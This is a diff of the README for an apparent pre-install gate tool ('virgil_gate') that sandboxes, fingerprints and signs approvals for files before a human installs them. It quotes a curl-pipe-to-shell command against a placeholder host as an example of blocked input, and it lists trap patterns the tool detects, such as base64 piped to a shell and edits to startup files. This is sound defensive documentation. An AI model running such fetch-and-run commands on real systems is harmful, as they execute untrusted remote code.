@@ -114,49 +114,37 @@ Use the same published test key as the examples above. It is not a secret. Use a
 ```bash
 export VIRGIL_GATE_HMAC_KEY='TEST-ONLY-DUMMY-KEY-not-a-secret-virgil-gate-fixtures'
 
-# 1. A harmless Python file. This uses the weaker checker (no Docker required).
-#    It runs a copy. It does not install the file. Exit code 0 means STAGED.
-python3 -m virgil_gate install check \
-  --artifact examples/samples/harmless_hello.py \
-  --runner audit --allow-weak-sandbox \
-  --as-of 2026-12-03T00:00:00Z
-
-# 2. A curl-pipe-to-shell command. Blocked. Nothing is downloaded and nothing is run.
+# A curl-pipe-to-shell command. Blocked. Nothing is downloaded and nothing is run.
 python3 -m virgil_gate install check \
   --command 'curl https://example.invalid/setup.sh | sh'
 
-# 3. Save the approval, then confirm the file was not swapped.
+# The built-in Python checker can run a copy and report what it saw.
+# A clean run is still blocked: that checker cannot sign an approval.
 python3 -m virgil_gate install check \
   --artifact examples/samples/harmless_hello.py \
-  --runner audit --allow-weak-sandbox \
-  --as-of 2026-12-03T00:00:00Z \
-  --out /tmp/virgil-install-receipt.json
-
-# Copy the receipt_sha256 from the JSON into /tmp/virgil-install-ack.txt (one line), then:
-python3 -m virgil_gate install verify \
-  --artifact examples/samples/harmless_hello.py \
-  --receipt /tmp/virgil-install-receipt.json \
-  --ack-file /tmp/virgil-install-ack.txt \
-  --require-ack \
-  --as-of 2026-12-03T00:00:00Z
+  --runner audit --allow-weak-sandbox
 ```
 
 `examples/pre-install-hook.py` is the same check, written so a person can put it in front of an install. The hook never installs.
+
+An approval is staged only when a sandbox **you** trust (`--runner plugin --trust-external-sandbox`) reports a clean run, or when a folder has no executable file and no agent or package config. `install verify` uses the current time, requires the human ack, and requires a container approval unless you pass `--no-require-ack` or `--no-require-container`. `--as-of` on `check` must be within five minutes of now. `verify` does not accept `--as-of`. `verify --emit DIR` copies the exact approved bytes into an empty folder. It still does not install them.
 
 ### What it does, in order
 
 1. **Copies the file** into a private folder and fingerprints it with sha256. For a folder, the fingerprint covers every file (a skill folder). A symlink or a hard link is refused, so the checker cannot be pointed at a different file than the one it hashed.
 2. **Reads the copy** for obvious traps before running anything: `curl | sh`, base64 piped into a shell, `exec` of a decoded payload, startup-file edits (shell rc, cron, launchd), privilege escalation, secret files, npm install scripts.
 3. **Runs a copy only inside a sandbox**, and only if the static check did not already block:
-   - `docker` (the default) — a throwaway container, **no network**, not root, capabilities dropped. If Docker is not installed, the answer is blocked.
-   - `audit` — a weaker checker that runs a Python file in a child process and stops network calls, writes outside the throwaway folder, and startup-file writes. It does not run unless you pass `--allow-weak-sandbox`. It does not run shell scripts.
-   - `plugin` — a program you supply, for a cloud VM or another sandbox later. It does not run unless you pass `--trust-external-sandbox`.
-4. **Signs a receipt** (HMAC-SHA256, same idea as the contract signature). You need `VIRGIL_GATE_HMAC_KEY`. No key, no approval.
-5. **Stages** only when the sandbox actually ran (or the folder had nothing to run) and reported a clean result. You get `requires_human_ack: true`, `installed: false`, `executed: false`.
+   - `docker` (the default) — a throwaway container, **no network**, not root, capabilities dropped, default seccomp left on, `--pull=never`, `--ipc=none`. The image must be pinned with `@sha256:…`. Shell scripts are not run. A clean container report is still not an approval: the program under test can rewrite a report written in the same container, and this checker does not yet have a separate network log.
+   - `audit` — runs a Python file as a **child** of the monitor (the sample does not get the result file or the nonce). It does not run unless you pass `--allow-weak-sandbox`. It does not run shell scripts, and it **never signs an approval**. The HMAC key is removed from the environment before the child starts.
+   - `plugin` — a program you supply. It does not run unless you pass `--trust-external-sandbox`. A pass from this runner means you trusted that program's report. This tool did not watch the run.
+4. **Signs a receipt** (HMAC-SHA256 over a domain-separated prefix plus canonical JSON) only for runners that are not the audit checker. The key must be at least 16 bytes, from an env var whose name looks like `VIRGIL_GATE_HMAC_KEY`.
+5. **Stages** only for a trusted external sandbox, or for a folder of plain notes with no executable file and no agent, IDE, or package config. You get `requires_human_ack: true`, `installed: false`, `executed: false`.
 
-Any of these is **blocked**: no report, a bad report, the file's sha256 does not match, the sandbox times out, the copy changes during the check.
+Any of these is **blocked**: no report, a bad report, a report the sample could have forged, the file's sha256 does not match, the sandbox times out, the copy changes during the check, more than one Python file, `setup.py` / `conftest.py` / `*.pth`, `exec` next to a network import, agent config (`.mcp.json`, `.claude/`, `.cursor/`, `.vscode/`, `.devcontainer/`), or package config.
 
-A zip or wheel is read for booby-trapped paths and obvious traps. The built-in runners do not execute it. Unpack it and check the folder, or plug in a sandbox that really runs it.
+A zip or wheel is read for booby-trapped paths and obvious traps. The built-in runners do not execute it.
+
+A sample can tell it is in the checker: `HOME` is the throwaway folder, bytecode writing is off, and the usual secret env vars are absent. That does not turn a quiet sample into an approval.
 
 ### Exit codes for install
 
@@ -166,7 +154,7 @@ A zip or wheel is read for booby-trapped paths and obvious traps. The built-in r
 | 3 | `BLOCKED` | Do not install. |
 | 4 | `INPUT_ERROR` | Bad arguments or unreadable file. One line of JSON. |
 
-The container runner is the one to use before a real install. The Python checker is there so you can try the flow on a laptop without Docker. A receipt from the Python checker says `"weak": true`. `install verify --require-container` rejects that weaker receipt.
+`install verify` requires the ack and a container approval unless you opt out with `--no-require-ack` or `--no-require-container`. The Python checker does not produce an approval to verify.
 
 ## What this does NOT do
 
@@ -176,7 +164,7 @@ The container runner is the one to use before a real install. The Python checker
 - **It does not verify facts itself.** It trusts that `verified: true` dependencies were checked by someone or something else; it only refuses when they weren't.
 - **It does not give financial, tax, or legal advice**, and does no tax or pricing math.
 - **It does not protect against someone who holds the HMAC key.** The signature stops edits by anyone (or any web page, file, or agent) without the key.
-- **It does not record the human's acknowledgment.** That happens outside this tool, against `plan_sha256`.
+- **`stage` does not record the human's acknowledgment.** That happens outside this tool, against `plan_sha256`. `install verify` checks an ack you pass in. It still does not install.
 - **It is not production-hardened or audited.** It's a small reference design with tests.
 
 ## Layout
